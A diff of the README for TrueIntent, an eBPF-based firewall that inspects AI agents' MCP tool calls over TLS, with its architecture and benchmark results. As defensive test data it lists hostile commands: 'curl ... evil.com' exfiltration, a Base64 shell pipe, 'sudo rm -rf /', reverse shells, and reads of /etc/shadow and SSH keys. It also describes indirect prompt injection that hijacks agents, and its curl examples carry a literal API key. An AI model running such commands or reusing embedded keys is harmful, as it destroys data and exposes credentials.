@@ -1,320 +1,441 @@
-# TrueIntent: eBPF Kernel Interceptor & 4-Layer Semantic Firewall for AI Agents
-
-> **Zero-Instrumentation, Kernel-Level Intrusion Detection and Active Policy Enforcement for the Model Context Protocol (MCP) over Encrypted TLS.**
+# TrueIntent: eBPF-Driven MCP Inspection & Security Firewall
 
 [![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
-[![eBPF Kernel](https://img.shields.io/badge/Kernel-Linux%20eBPF%20Uprobes-emerald.svg)](https://ebpf.io/)
-[![MCP Compliance](https://img.shields.io/badge/Protocol-Model%20Context%20Protocol%20(JSON--RPC%202.0)-indigo.svg)](https://modelcontextprotocol.io/)
-[![OWASP LLM Top 10](https://img.shields.io/badge/Security-OWASP%20LLM%20Top%2010%20%26%20MITRE%20ATLAS-rose.svg)](https://owasp.org/www-project-top-10-for-large-language-model-applications/)
-[![Groq LPU](https://img.shields.io/badge/Inference-Groq%20LPU%20%26%20xAI%20Grok-cyan.svg)](https://groq.com/)
 
-> 📄 **New Benchmark Evaluation Reports**:
-> - [**`EVALUATION.md`**](EVALUATION.md) (`evaluation.readme`): Full 50-test end-to-end AI Agent + Kernel Firewall walkthrough table & Dual-Defense matrix.
-> - [**`REPOSITORIES_EXPLANATION.md`**](REPOSITORIES_EXPLANATION.md): Deep-dive academic explanation of the 3 official benchmark repositories (**Meta CyberSecEval**, **Microsoft BIPIA**, **UIUC InjecAgent**).
+Kernel-boundary inspection and policy enforcement for the Model Context Protocol (MCP) over TLS connections.
 
 ---
 
-## 1. Executive Summary & Problem Statement
+## 1. Overview and Problem Statement
 
-Autonomous AI agents increasingly utilize the **Model Context Protocol (MCP)** to interact with operating system tools, run shell commands, inspect files, access databases, and make remote network requests over encrypted HTTPS/TLS sessions.
+Autonomous AI agents use the Model Context Protocol (MCP) to interact with external tools, execute system commands, access files, and communicate with services over HTTPS/TLS connections.
 
-However, existing agent security approaches suffer from critical vulnerabilities:
-1. **The TLS Blind Spot:** Traditional network firewalls (like iptables, nftables, or standard packet sniffers) cannot inspect JSON-RPC tool calls because they are encapsulated within end-to-end encrypted TLS tunnels.
-2. **Intrusive In-Process Proxies:** Application-level guardrails (like Meta's mcpguard) require altering agent source code, wrapping SDK clients, or placing untrusted middleware proxies in the communication path.
-3. **Fragility & Bypassability:** If an attacker compromises an agent process or leverages indirect prompt injection, in-process guards can be disabled, monkey-patched, or bypassed altogether.
+Existing defenses rely primarily on in-process guardrails (such as SDK wrappers or local middleware proxies). These approaches have several operational limitations:
+* **Intrusive Integration:** Requiring modifications to agent source code or SDK client configurations.
+* **TLS Blind Spot:** Traditional network firewalls and packet sniffers observe only encrypted TLS records, unable to inspect plaintext JSON-RPC payloads.
+* **Process Coupling:** In-process guardrails share memory and execution context with the agent. If the agent process is compromised or executes instructions outside the wrapped SDK, controls can be bypassed or disabled.
+* **Evasion Vulnerabilities:** Basic keyword matching fails when payloads use character encoding, multi-turn staging, or shell quote splitting.
 
-### The TrueIntent Solution
-
-**TrueIntent** intercepts encrypted MCP traffic at the **Linux kernel boundary using eBPF uprobes**. By attaching directly to user-space cryptographic entrypoints (`SSL_write` and `SSL_read` in `libssl.so`), TrueIntent captures plaintext JSON-RPC tool calls directly before encryption and after decryption. 
-
-Every tool call travels through a **4-Layer Real-Time Security Pipeline**:
-* **Layer 1: Capability Policy Engine** — Validates tools and path boundaries against a strict default-deny schema.
-* **Layer 2: Deobfuscation Engine** — Unmasks evasion techniques (Base64, Hex escaping, Unicode obfuscation).
-* **Layer 3: Semantic Threat Inspector** — Scans command arguments against 60+ adversarial signatures and MITRE ATLAS threat models.
-* **Layer 4: Kernel eBPF IPS Enforcement** — Enforces active out-of-band packet termination (`HTTP 403 Forbidden`) via the local Intrusion Prevention System before unauthorized commands execute.
-
----
-
-## 2. Technical Architecture
+TrueIntent addresses these issues by operating at the Linux kernel boundary using extended Berkeley Packet Filters (eBPF). By attaching uprobes to OpenSSL (`libssl.so`), TrueIntent observes plaintext tool invocations immediately before encryption and after decryption. A four-layer pipeline performs stream reconstruction, capability validation, payload deobfuscation, and semantic threat inspection without modifying agent or MCP server code.
 
 ```text
-┌────────────────────────────────────────────────────────────────────────────────────────┐
-│                                   LINUX USER SPACE                                     │
-│                                                                                        │
-│   ┌─────────────────────┐       HTTPS / TLS 1.3 JSON-RPC       ┌───────────────────┐   │
-│   │   AI Agent / LLM    │ ───────────────────────────────────► │  MCP Tool Server  │   │
-│   │ (Groq LPU / xAI)   │                                      │  (127.0.0.1:8443) │   │
-│   └──────────┬──────────┘                                      └─────────▲─────────┘   │
-│              │                                                           │             │
-│              ▼                                                           │             │
-│       ┌──────────────┐                                                   │             │
-│       │  libssl.so   │                                                   │             │
-│       │ (SSL_write)  │                                                   │             │
-└───────┴──────┬───────┴───────────────────────────────────────────────────┼─────────────┘
-               │ (uprobe event hook)                                       │
-┌──────────────▼───────────────────────────────────────────────────────────┼─────────────┐
-│                                 LINUX KERNEL (eBPF)                      │             │
-│                                                                          │             │
-│   ┌──────────────────────────────────────────────────────────────┐       │             │
-│   │ Module 1: eBPF Interceptor (sslsniff / BCC Uprobes)          │       │             │
-│   │ Zero-copy plaintext buffer capture across TCP/TLS sockets     │       │             │
-│   └──────────────────────────────┬───────────────────────────────┘       │             │
-└──────────────────────────────────┼───────────────────────────────────────┼─────────────┘
-                                   │ Structured RingBuffer Stream          │
-┌──────────────────────────────────▼───────────────────────────────────────┼─────────────┐
-│                            TRUEINTENT 4-LAYER FIREWALL                   │             │
-│                                                                          │             │
-│   ┌──────────────────────────────────────────────────────────────┐       │             │
-│   │ Module 2: Stream Parser (TCP Reassembly & JSON-RPC Decoder)  │       │             │
-│   └──────────────────────────────┬───────────────────────────────┘       │             │
-│                                  │ Clean Tool Call Packet                │             │
-│   ┌──────────────────────────────▼───────────────────────────────┐       │             │
-│   │ Shield 1: Capability Policy Engine (module3-policy/)         │       │             │
-│   │ Enforces capability schema & canonical path whitelist        │       │             │
-│   └──────────────────────────────┬───────────────────────────────┘       │             │
-│                                  │ Passed Schema                         │             │
-│   ┌──────────────────────────────▼───────────────────────────────┐       │             │
-│   │ Shield 2: Deobfuscation Engine (AdvancedDeobfuscator)        │       │             │
-│   │ Unmasks Base64, Hex, URL, and Unicode evasion payloads       │       │             │
-│   └──────────────────────────────┬───────────────────────────────┘       │             │
-│                                  │ Normalized Payload                    │             │
-│   ┌──────────────────────────────▼───────────────────────────────┐       │             │
-│   │ Shield 3: Semantic Threat Inspector (module4-semantic/)      │       │             │
-│   │ Scans for C2 exfiltration, prompt injection, sudo, chaining  │       │             │
-│   └──────────────────────────────┬───────────────────────────────┘       │             │
-│                                  │ Decision Verdict                      │             │
-│                                  ▼                                       │             │
-│              ┌───────────────────────────────────────┐                   │             │
-│              │  Shield 4: Kernel IPS Enforcement     │ ──────────────────┘             │
-│              │  • Benign  ──► HTTP 200 Allow         │  (Out-of-band Drop Signal       │
-│              │  • Malicious ──► HTTP 403 Forbidden    │   on Port 8444)                 │
-│              └───────────────────────────────────────┘                                 │
-└────────────────────────────────────────────────────────────────────────────────────────┘
++----------------------------------------------------------------------------------------+
+|                                   LINUX USER SPACE                                     |
+|                                                                                        |
+|   +---------------------+       HTTPS / TLS 1.3 JSON-RPC       +-------------------+   |
+|   |   AI Agent / LLM    | -----------------------------------> |  MCP Tool Server  |   |
+|   | (Groq LPU / xAI)    |                                      |  (127.0.0.1:8443) |   |
+|   +----------+----------+                                      +---------^---------+   |
+|              |                                                           |             |
+|              v                                                           |             |
+|       +--------------+                                                   |             |
+|       |  libssl.so   |                                                   |             |
+|       | (SSL_write / |                                                   |             |
+|       |  SSL_read)   |                                                   |             |
+|   +---+------+-------+---------------------------------------------------+---------+   |
+|   |          | (uprobe event hook: plaintext copy)                                 |   |
++---|----------|---------------------------------------------------------------------|---+
+|   |          v                                                                     |   |
+|   |   +--------------------------------------------------------------+             |   |
+|   |   | LINUX KERNEL (eBPF)                                          |             |   |
+|   |   | Module 1: eBPF Interceptor (sslsniff / BCC uprobes)          |             |   |
+|   |   +------------------------------+-------------------------------+             |   |
+|   +----------------------------------|---------------------------------------------+   |
+|                                      | Structured RingBuffer Stream                    |
+|       +------------------------------v-------------------------------+                 |
+|       | TRUEINTENT 4-LAYER ANALYSIS ENGINE                           |                 |
+|       |                                                              |                 |
+|       | Module 2: Stream Parser (TCP Reassembly & JSON-RPC Decoder)  |                 |
+|       +------------------------------+-------------------------------+                 |
+|                                      | Clean Tool Call Packet                          |
+|       +------------------------------v-------------------------------+                 |
+|       | Layer 1: Capability Policy Engine (module3-policy/)          |                 |
+|       | Enforces tool schema & canonical path whitelist              |                 |
+|       +------------------------------+-------------------------------+                 |
+|                                      | Passed Schema                                   |
+|       +------------------------------v-------------------------------+                 |
+|       | Layer 2: Deobfuscation Engine (AdvancedDeobfuscator)         |                 |
+|       | Unmasks Base64, Hex, URL, Unicode, and Quote Splitting       |                 |
+|       +------------------------------+-------------------------------+                 |
+|                                      | Normalized Payload                              |
+|       +------------------------------v-------------------------------+                 |
+|       | Layer 3: Semantic Threat Inspector (module4-semantic/)       |                 |
+|       | Scans for C2 exfiltration, privesc, shells, injection        |                 |
+|       +------------------------------+-------------------------------+                 |
+|                                      | Decision Verdict                                |
+|                                      v                                                 |
+|       +--------------------------------------------------------------+                 |
+|       | Layer 4: IPS Enforcement                                     |                 |
+|       | • Benign Request  --> HTTP 200 Allow                         |                 |
+|       | • Threat Detected --> HTTP 403 Forbidden Drop Signal         |                 |
+|       |   (Out-of-band POST to :8444/ips-control) -------------------+                 |
+|       +--------------------------------------------------------------+                 |
++----------------------------------------------------------------------------------------+
 ```
 
 ---
 
-## 3. High-Speed AI Agent & LPU Optimization
+## 2. Architecture and Pipeline Components
 
-TrueIntent integrates with an OpenAI-compatible agent loop supporting both **Groq LPU inference** and **xAI Grok**.
+TrueIntent operates as a modular, decoupled pipeline:
 
-### Why Was Grok Slow and How Was It Refined?
-
-In standard implementations, LLM agent tool calling experiences high latency (3,000ms – 8,000ms per turn) due to:
-1. **Fresh TLS Handshake Renegotiation:** Using standard `urllib.request.urlopen` spawns a new DNS resolution, TCP handshake, and TLS 1.3 negotiation on every turn, adding 300ms–800ms per roundtrip.
-2. **Unbounded Model Reasoning & Sampling:** High sampling temperatures and lack of token bounds cause the LLM to output rambling justifications before emitting tool JSON.
-3. **Redundant Post-Block Turns:** When a tool call is dropped by a security rule, naive agents send the error back to the LLM for multiple additional turns just to explain the block.
-
-### Applied Speed & Refinement Optimizations
-
-* **Persistent Connection Pooling:** Implemented a unified `requests.Session` with HTTP Keep-Alive and connection pooling. Subsequent calls reuse the established TLS socket, reducing network latency by over **60%**.
-* **Ultra-Fast LPU Engine:** Configured default inference on Groq's Language Processing Units (LPUs):
-  * **`qwen/qwen3.8-27b`**: **~270ms** average latency with deterministic function calling (**Recommended**).
-  * **`openai/gpt-oss-120b`**: **~440ms** latency for complex multi-step reasoning.
-  * **`openai/gpt-oss-20b`**: **~590ms** balanced execution.
-* **Deterministic Bounded Generation:** Enforced `temperature=0.0` and `max_tokens=512` to ensure immediate, zero-jitter tool invocation.
-* **Security Short-Circuiting:** Once a tool call is intercepted and blocked at Layer 1 or Layer 3, TrueIntent immediately synthesizes the security audit report and terminates the turn loop, preventing redundant API queries.
-* **4x Fast Demo Playback:** Streamlined animated preset delays from 500ms down to a crisp 60ms for instantaneous, buttery visual feedback.
+* **Module 1: eBPF Interceptor (`module1-interceptor/`)**  
+  Attaches eBPF user-space probes (uprobes) to `SSL_write` and `SSL_read` functions in OpenSSL (`libssl.so.3`). It extracts plaintext socket buffers across active connections without breaking the TLS session and streams events (`conn_id`, `data`, timestamp) into user space via a BCC ring buffer.
+* **Module 2: Stream Parser (`module2-parser/`)**  
+  Maintains connection-specific buffers to handle TCP segmentation and fragmented TLS writes. It strips HTTP/SSE framing, handles batched tool calls, and extracts reconstructed JSON-RPC 2.0 objects. Malformed or unparseable messages are flagged as invalid.
+* **Layer 1: Capability Policy Engine (`module3-policy/`)**  
+  Enforces a fail-closed, default-deny capability policy (`policy.json`). It verifies whether an agent is permitted to invoke the target tool, validates parameter schemas, and canonicalizes file paths (resolving `..`, `%2f`, and null bytes) against an allowed directory prefix.
+* **Layer 2: Deobfuscation Engine (`module4-semantic/inspector.py`)**  
+  Recursively unwraps obfuscated payloads up to 10 iterations. Handled schemes include Base64, hexadecimal escapes (`\x..`), URL encoding, Unicode variations, and shell quote concatenation (e.g., `s''u'd'o`).
+* **Layer 3: Semantic Threat Inspector (`module4-semantic/inspector.py`)**  
+  Evaluates normalized command and query parameters against 60+ threat signatures mapped to the OWASP LLM Top 10 and MITRE ATLAS matrices. Covered categories include unauthorized data exfiltration, reverse TCP shells, privilege escalation (`sudo`, `chmod +s`), destructive actions (`rm -rf`), persistence (`crontab`, `authorized_keys`), and command chaining (`;`, `&&`, `|`, `$(...)`).
+* **Layer 4: IPS Enforcement (`demo-ips/server.py` & `inspector.py`)**  
+  Applies decisions out-of-band to terminate malicious requests before execution.
 
 ---
 
-## 4. Award-Winning Security Flow Visualizer (Frontend)
+## 3. Enforcement Mechanism
 
-TrueIntent features a modern, clean, Awwwards-style developer frontend built with:
-* **Editorial Obsidian Palette:** Deep carbon background (`#07090e`), crisp 1px precision borders (`rgba(255, 255, 255, 0.08)`), and high-contrast typography (`Plus Jakarta Sans` + `JetBrains Mono`).
-* **Zero AI Clutter:** Free of tacky pastel gradients, canvas confetti, 8-bit audio beeps, and marketing buzzwords. Built like high-end developer infrastructure (Linear, Vercel, Stripe Radar).
-* **Command Bar (Cmd+K style):** Monospaced prompt terminal supporting keyboard execution (`⌘ + Enter` or `Ctrl + Enter`).
-* **Interactive 6-Stage Pipeline:** Visualizes the journey of packets through the user space, Linux kernel, policy engine, deobfuscator, threat inspector, and eBPF wire drop.
-* **Live Dual-Pane Inspection:**
-  * **Left:** AI Agent execution transcripts with multi-turn step selector.
-  * **Right:** Real-time kernel wire inspector displaying raw JSON-RPC packets and millisecond latency breakdowns.
-* **Dynamic Engine Switcher:** Allows live switching between Qwen 27B LPU, GPT-OSS 120B, and GPT-OSS 20B directly from the navigation bar.
+The eBPF uprobes on `SSL_write` and `SSL_read` function as passive observability hooks; **uprobes do not directly drop or modify packets inside the Linux kernel**. Active enforcement operates as follows:
 
----
+1. **Interception & Detection:** The eBPF interceptor forwards plaintext buffers through the user-space pipeline (`parser.py` -> `engine.py` -> `inspector.py`).
+2. **Out-of-Band Drop Signal:** When Layer 1 or Layer 3 identifies a violation, `inspector.py` (or the evaluation agent) issues an HTTP POST request to the server's dedicated IPS control endpoint:
+   ```http
+   POST http://127.0.0.1:8444/ips-control
+   Content-Type: application/json
 
-## 5. Credible Sources for Testing Real-World Scenarios
-
-To validate TrueIntent against real-world adversarial attacks and enterprise threats, the project is tested and benchmarked against authoritative industry security frameworks:
-
-### 1. OWASP Top 10 for LLM Applications (2025/2026)
-* **LLM01: Prompt Injection (Direct & Indirect):** Tested via concealed instructions inside third-party documents (e.g. GitHub issue `#42`). TrueIntent blocks the hijacked tool call in Turn 2.
-  * *Credible Source:* [OWASP LLM Security Project](https://owasp.org/www-project-top-10-for-large-language-model-applications/)
-  * *Benchmark Dataset:* **BIPIA (Benchmark for Indirect Prompt Injection Attacks)** by Microsoft Research.
-* **LLM02: Sensitive Information Disclosure:** Path traversal attempts targeting Linux password hashes (`/etc/shadow`, `/etc/passwd`) or API credentials (`~/.ssh/id_rsa`, `.env`). TrueIntent's Policy Engine enforces canonical path validation and immediately drops traversal attempts.
-* **LLM06: Excessive Agency / Overprivileged Tools:** AI models requesting execution of unapproved capabilities (e.g., unauthorized disk wipes or reverse shells). Layer 1 rejects any tool not in `policy.json`.
-* **LLM08: Vector & SSRF Attacks:** Prohibits tool arguments from targeting internal metadata IP addresses (`169.254.169.254`) or loopback services.
-
-### 2. MITRE ATLAS (Adversarial Threat Landscape for AI Systems)
-Modeled directly after MITRE ATT&CK, ATLAS provides the industry benchmark for AI threat behaviors:
-* **AML.T0051 (LLM Prompt Injection):** Direct and indirect system prompt override attempts.
-* **AML.T0054 (LLM Jailbreak & Evasion):** Adversarial encoding techniques (Base64 encoding, hex escapes, unicode obfuscation) designed to evade keyword filters. Layer 2 unmasks encoded payloads before evaluation.
-* **AML.T0043 (Data Exfiltration via AI Agent):** Tricking agents into uploading proprietary algorithms or tokens to an attacker-controlled C2 server via `curl`, `wget`, or network sockets. Layer 3 flags destination URLs and drops outbound transmission.
-* **AML.T0024 (Execution via Tool Calling):** Shell command chaining (`;`, `&&`, `|`, `$(...)`), subshells, and privilege escalation (`sudo`, `chmod +s`).
-  * *Credible Source:* [MITRE ATLAS Matrix](https://atlas.mitre.org/)
-
-### 3. Academic & Industry Red-Teaming Benchmarks
-* **AgentBench & ToolBench:** Evaluating agent tool-calling integrity and decision boundaries under noisy or adversarial environments.
-* **HarmBench & AdvGLUE:** Standardized automated red-teaming evaluating evasion against safety alignment.
-* **JailbreakBench / WildJailbreak:** Curated repositories of in-the-wild prompt injection vectors.
-
-### 4. Real-World CVE Corpora
-TrueIntent's rule engine covers known vulnerabilities in AI agent and MCP architectures:
-* **CVE-2024-5184:** Remote code execution in MCP server tool parameters.
-* **CVE-2023-29374:** LangChain arbitrary code execution via shell tool.
-* **CVE-2024-3568:** LlamaIndex SSRF and command injection.
-* **CVE-2024-5565:** Model Context Protocol client-side command injection.
+   {"action": "block", "request_id": 2}
+   ```
+3. **Connection Termination:** The MCP server (`demo-ips/server.py`), listening on port 8443 for TLS MCP requests and port 8444 for IPS control, records the blocked `request_id` in memory (`blocked_requests`). When the corresponding tool call arrives on port 8443, the server aborts processing and returns an **HTTP 403 Forbidden** error response:
+   ```json
+   {
+     "jsonrpc": "2.0",
+     "id": 2,
+     "error": {
+       "code": -32000,
+       "message": "CRITICAL: Blocked by TrueIntent eBPF IPS Enforcement"
+     }
+   }
+   ```
+   No system command or restricted file access is executed.
 
 ---
 
-## 6. Real-World Threat Scenario Catalog
+## 4. Empirical Evaluation (Stage-I Benchmark)
 
-TrueIntent comes pre-configured with 6 verified scenarios demonstrating defense across the entire attack spectrum:
+The system was evaluated using an end-to-end benchmark of 50 tests consisting of 44 attack prompts and 6 benign baseline developer operations. Attack prompts were sampled from established public corpora:
+* **UIUC InjecAgent:** 12 cases (tool exfiltration, privilege escalation, file tampering, persistence)
+* **Microsoft BIPIA:** 12 cases (indirect prompt injection, reverse shells, clipboard/screen capture)
+* **Meta CyberSecEval:** 12 cases (jailbreaks, roleplay bypass, token smuggling, payload splitting)
+* **PayloadsAllTheThings & SecLists:** 8 cases (Base64 pipes, hex escapes, quote concatenation, traversal)
+* **Control Baseline:** 6 benign operations (`ping`, `git status`, `uptime`, `df -h`, public GitHub issue read, baseline documentation read)
 
-| # | Scenario Title | Category | Attack Vector / Tool | Defense Layer | Expected Verdict |
-|---|---|---|---|---|---|
-| **1** | **Network Health Check** | Benign | `ping(host='127.0.0.1')` | All 4 Layers | ✅ **HTTP 200 OK** |
-| **2** | **Workspace File Read** | Benign | `read_file(path='BASELINE_VERSION.md')` | Layer 1 (Whitelist) | ✅ **HTTP 200 OK** |
-| **3** | **Indirect Prompt Injection** | Attack | `read_file(.../proprietary_ai_algorithm.py)` | Layer 1 & Layer 3 | ⛔ **HTTP 403 BLOCKED** |
-| **4** | **Shadow File Traversal** | Attack | `read_file(path='/etc/shadow')` | Layer 1 (Policy Engine) | ⛔ **HTTP 403 BLOCKED** |
-| **5** | **Attacker C2 Exfiltration** | Attack | `execute_command(cmd='curl ... evil.com')` | Layer 3 (Threat Inspector) | ⛔ **HTTP 403 BLOCKED** |
-| **6** | **Base64 Camouflage Evasion** | Attack | `execute_command(cmd='echo Y2F0... \| sh')` | Layer 2 & Layer 3 | ⛔ **HTTP 403 BLOCKED** |
+### Two-Stage Evaluation Design
+1. **Stage 1 (LLM Agent Alignment):** Each prompt is dispatched to a live LLM agent (Groq-hosted, `temperature=0.0`, `max_tokens=512`). The agent either refuses the request based on its safety alignment or generates a tool invocation.
+2. **Stage 2 (TrueIntent Firewall):** Any tool call generated by the agent is sent across the TLS link and inspected by TrueIntent.
+
+### Summary of Results
+
+| Metric | Target | Result (Stage-I Report) | Result (Results CSV) | Status |
+| :--- | :---: | :---: | :---: | :---: |
+| **Attack Prompts Evaluated** | - | 44 | 44 | - |
+| **Agent Self-Refusal Rate** | Baseline | 54.5% (24 / 44) | 47.7% (21 / 44) | - |
+| **Agent Fooled (Tool Dispatched)** | - | 45.5% (20 / 44) | 52.3% (23 / 44) | - |
+| **Firewall Bypass Rate** | 0% | **0% (0 / 20 blocked)** | **0% (0 / 23 blocked)** | **Met** |
+| **Benign Prompts Evaluated** | - | 6 | 6 | - |
+| **Benign Clean Executed** | 100% | 83.3% (5 / 6) | 83.3% (5 / 6) | - |
+| **False-Positive Rate (FPR)** | $\le 5\%$ | **16.7% (1 / 6)** | **16.7% (1 / 6)** | **Not Met** |
+| **Mean Pipeline Latency** | < 1 ms | **~0.70 ms** | **0.71 ms** (outlier 7.98 ms) | **Met** |
+
+*Note on False Positive:* Test `BENIGN-06` (`read_file BASELINE_VERSION.md`) was blocked because the file resided outside the restricted sandbox root configured in `policy.json`. This was a policy path tuning configuration, not a pattern matching failure.
+
+### Layer Contributions (Attacks Reaching Firewall)
+
+| Layer | Stage-I Report Count | Results CSV Count | Primary Attack Types Blocked |
+| :--- | :---: | :---: | :--- |
+| **Layer 1: Capability Policy** | 7 | 8 | Disallowed tools (`fetch_url`), forbidden paths (`/etc/shadow`, `~/.ssh/id_rsa`, `.env`) |
+| **Layer 2: Deobfuscation Engine** | 3 | 3 | Base64-encoded shell pipes, hex-encoded execution |
+| **Layer 3: Semantic Inspector** | 10 | 12 | Command chaining (`;`, `&&`, `\|`), reverse shells (`socket`, `nc -e`), data exfiltration (`curl -X POST`, `rsync`) |
+| **Total Blocked by TrueIntent** | **20** | **23** | **Zero bypasses on attacks that fooled the agent** |
+
+### Latency and Overhead Breakdown (Ubuntu 24.04, Kernel 6.8)
+
+| Component / Measurement | Baseline | With TrueIntent | Added Overhead |
+| :--- | :---: | :---: | :---: |
+| **Local Tool Execution (`ping`)** | 0.84 ms | 1.98 ms | +1.14 ms |
+| **Layer 1 Policy Evaluation** | - | 0.16 ms | 0.16 ms |
+| **Layer 2 Deobfuscation Scan** | - | 0.45 ms | 0.45 ms |
+| **Layer 3 Semantic Scan** | - | 0.58 ms | 0.58 ms |
+| **Kernel Wire Interception** | - | 0.08 ms | 0.08 ms |
+| **Full Sequential Layer Sum** | - | 1.27 ms | 1.27 ms |
+| **Mean Benchmark Latency** | - | **0.71 ms** | **0.71 ms** |
+| **Model Inference Turn (Reference)** | ~320 ms | ~322 ms | Negligible (~0.2%) |
+
+*Note on Latency Sum vs. Benchmark Mean:* The sum of isolated layer benchmarks equals 1.27 ms, whereas the observed benchmark average was ~0.71 ms. This occurs because the pipeline short-circuits on failure: requests failing Layer 1 schema or path checks exit early, skipping Layer 2 and Layer 3 evaluation.
+
+### Research Hypotheses Verification
+
+| Hypothesis | Description | Pass Criterion | Empirical Evidence | Verdict |
+| :--- | :--- | :--- | :--- | :---: |
+| **H1** | **No Bypass** | Bypass rate = 0% on attacks reaching firewall | 0 of the attacks that fooled the agent were executed | **Supported** *(on tested set)* |
+| **H2** | **Low Overhead** | Pipeline latency < 1 ms per call | Benchmark mean latency was ~0.71 ms | **Supported** |
+| **H3** | **Low False Positives** | False-positive rate $\le 5\%$ | 1 of 6 benign calls blocked (16.7%) | **Not Supported** |
+| **H4** | **Evasion Robustness** | 100% of evasion attacks reaching firewall blocked | All evasion payloads reaching firewall were unmasked and blocked | **Supported** *(on tested payloads)* |
 
 ---
 
-## 7. Quickstart & Installation
+## 5. System Requirements and Prerequisites
 
-### Prerequisites
-* **Operating System:** Linux (Ubuntu 22.04 LTS or 24.04 LTS recommended, Kernel >= 5.15)
-* **Python:** Python 3.10+
-* **Dependencies:** BCC tools, OpenSSL 3.x, Linux headers
-* **Root Privileges:** Required for kernel eBPF uprobe attachment (standard user supported for TLS stream mode)
+* **Operating System:** Linux Ubuntu 22.04 LTS or 24.04 LTS (Linux Kernel $\ge 5.15$, tested on 6.8)
+* **Kernel Permissions:** `root` or `sudo` privileges (required to load eBPF programs via BCC)
+* **OpenSSL Library:** `libssl.so.3` (typically located at `/usr/lib/x86_64-linux-gnu/libssl.so.3`)
+* **Python Runtime:** Python 3.10+
 
-### 1. Install System Packages
+### System Packages Installation
 ```bash
 sudo apt update
 sudo apt install -y bpfcc-tools linux-headers-$(uname -r) python3-bpfcc python3-pip git curl
 pip3 install requests
 ```
 
-Verify your OpenSSL shared library location:
+Verify OpenSSL availability:
 ```bash
 ldconfig -p | grep libssl.so
-# Typically /usr/lib/x86_64-linux-gnu/libssl.so.3
-```
-
-### 2. Configure API Credentials
-Edit `env/.env` to configure your Groq or xAI API key:
-```bash
-# env/.env
-GROK_API_KEY=gsk_your_groq_api_key_here
-GROK_BASE_URL=https://api.groq.com/openai/v1
-GROK_MODEL=qwen/qwen3.8-27b
 ```
 
 ---
 
-## 8. Running TrueIntent
+## 6. Execution and Quickstart Guide
 
-### Option A: Launch the Interactive Security Flow Visualizer (Recommended)
-Launch the modern web visualizer on port 8080:
-```bash
-python3 frontend/app.py
-```
-Open **`http://127.0.0.1:8080`** in your browser.
-* Click any scenario card to inspect the packet flow.
-* Switch between **Fast Replay** (instant simulation) and **Live LPU Agent** (live Groq LLM queries).
-* Select your desired inference engine (**Qwen 27B LPU**, **GPT-OSS 120B**, or **GPT-OSS 20B**).
+### Service Endpoints and Port Allocations
 
-### Option B: Run the Grok AI CLI Agent
-To interact with the agent directly from the terminal:
-```bash
-python3 grok_agent.py
-```
-Type any natural command (e.g., `Ping 127.0.0.1`) or type `test-injection` to simulate the indirect prompt injection attack.
+| Component | Endpoint | Source File | Purpose |
+| :--- | :--- | :--- | :--- |
+| **TLS MCP Server** | `https://127.0.0.1:8443/mcp` | `demo-ips/server.py` | Local HTTPS server executing tools (`ping`, `read_file`, `execute_command`) |
+| **IPS Control Plane** | `http://127.0.0.1:8444/ips-control` | `demo-ips/server.py` | Out-of-band endpoint for request blocking and state clearing |
+| **Web Flow Visualizer** | `http://127.0.0.1:8080` | `frontend/app.py` | Browser UI showing packet routing, layer checks, and telemetry |
+| **Audit Dashboard** | `http://127.0.0.1:5000` | `demo-ips/dashboard.py` | Local monitoring dashboard for event logs |
 
-### Option C: Run the Full End-to-End Kernel Pipeline
-To start the live TLS MCP server, dashboard, and kernel eBPF sniffer simultaneously:
+---
+
+### Step 1: Start Core Services and Pipeline
+
+To start the TLS server, dashboard, 4-layer inspection pipeline, and visualizer simultaneously:
 ```bash
-bash run_all.sh
+sudo bash run_all.sh
 ```
 
-### Option D: Run Automated Pipeline Integration Test
+Alternatively, run components across dedicated terminals:
+
+**Terminal 1 (Local TLS MCP Server):**
+```bash
+cd demo-ips
+python3 server.py
+```
+
+**Terminal 2 (eBPF Interceptor and Inspection Pipeline):**
+```bash
+sudo python3 -u module1-interceptor/sniff_bcc_simple.py 2>&1 | \
+  python3 -u module2-parser/parser.py 2>&1 | \
+  python3 -u module3-policy/engine.py 2>&1 | \
+  python3 -u module4-semantic/inspector.py
+```
+
+**Terminal 3 (Web Flow Visualizer):**
+```bash
+./run_visualizer.sh
+```
+Open **`http://127.0.0.1:8080`** in a browser to monitor request execution.
+
+---
+
+### Step 2: Send Test Requests via cURL
+
+**Benign Tool Invocation (`ping`):**
+```bash
+curl -sk -X POST https://127.0.0.1:8443/mcp \
+  -H "X-API-Key: qucHMIbXHvj5JiVjPYSpkotBtDJeOe9e5OzreZPfrZE" \
+  -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"ping","arguments":{"host":"127.0.0.1"}}}'
+```
+*Expected Server Output:* `HTTP 200 OK` with `{"jsonrpc": "2.0", "id": 1, "result": {"status": "success", ...}}`.
+
+**Malicious Command Injection (`sudo rm -rf`):**
+```bash
+curl -sk -X POST https://127.0.0.1:8443/mcp \
+  -H "X-API-Key: qucHMIbXHvj5JiVjPYSpkotBtDJeOe9e5OzreZPfrZE" \
+  -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"execute_command","arguments":{"cmd":"sudo rm -rf /"}}}'
+```
+*Expected Server Output:* `HTTP 403 Forbidden` with `CRITICAL: Blocked by TrueIntent eBPF IPS Enforcement`.
+
+---
+
+### Step 3: Run Automated Pipeline Tests
+
+Execute the automated integration suite:
 ```bash
 sudo bash test_full_pipeline.sh
 ```
+This tests benign calls, command injection rejection, path traversal prevention, obfuscation handling, rate limiting, and API key authentication.
+
+To run the 50-test benchmark harness:
+```bash
+python3 module7-evaluation/run_50_test_agent_evaluation.py
+```
+Results are logged to `module7-evaluation/evaluation_50_results.csv`.
 
 ---
 
-## 9. Performance & Benchmarking
+## 7. Real-World Attack Scenarios Implemented
 
-Benchmarking conducted on Ubuntu 24.04 LTS with Linux Kernel 6.8:
+The repository contains concrete attack and demonstration scenarios:
 
-| Operation | Baseline (Direct / No Firewall) | With TrueIntent 4-Layer Firewall | Security Overhead |
-|---|---|---|---|
-| **Local Tool Execution (`ping`)** | 0.84 ms | 1.98 ms | **+1.14 ms** |
-| **Layer 1 Policy Evaluation** | N/A | 0.16 ms | < 0.2 ms |
-| **Layer 2 Deobfuscation Scan** | N/A | 0.45 ms | < 0.5 ms |
-| **Layer 3 Semantic Threat Scan** | N/A | 0.58 ms | < 0.6 ms |
-| **Kernel Wire Interception** | N/A | 0.08 ms | < 0.1 ms |
